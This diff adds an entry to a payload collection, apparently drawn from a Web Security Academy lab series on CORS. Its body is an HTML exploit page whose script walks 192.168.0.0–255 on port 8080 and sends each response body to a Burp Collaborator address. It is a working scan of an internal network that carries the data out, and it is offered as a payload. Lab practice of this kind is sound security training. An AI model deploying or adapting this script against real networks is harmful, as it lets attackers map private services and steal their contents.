@@ -1,0 +1,41 @@
+id: wsa/cors/lab-04/cors-lab-04-step-1.html
+title: cors-lab-04-step-1.html
+category: Payloads
+tool: null
+vuln_class: Cors
+tags:
+- wsa
+- cors
+- html
+source_repo: Web-Security-Academy-Series
+source_path: cors/lab-04/cors-lab-04-step-1.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/cors/lab-04/cors-lab-04-step-1.html
+source_license: GPL-3.0-or-later
+upstream_hash: 5b1eebaec8e87c919437c8fd542be476b6e6ddd0287b3c357d1e1f7929cc5f34
+ingest_hash: 49a92b28c5232b9afb386649f3516c63d1091b7e4380c2a5ffd2144cb5ca93f8
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # cors-lab-04-step-1.html
+
+  ```html
+  <html>
+      <script>
+          collaboratorURL = 'http://d4i329wl1e1wjgh7cec94oo51w7mvb.burpcollaborator.net'
+
+          for (let i=0; i<256; i++){
+              fetch('http://192.168.0.' + i + ':8080')
+              .then(response => response.text())
+              .then (text => {
+                  try {
+
+                  fetch(collaboratorURL + '?ip=' + 'http://192.168.0.' + i + "&code=" + encodeURIComponent(text))
+                  } catch(err){
+
+                  }
+              })
+          }
+      </script>
+  </html>
+  ```
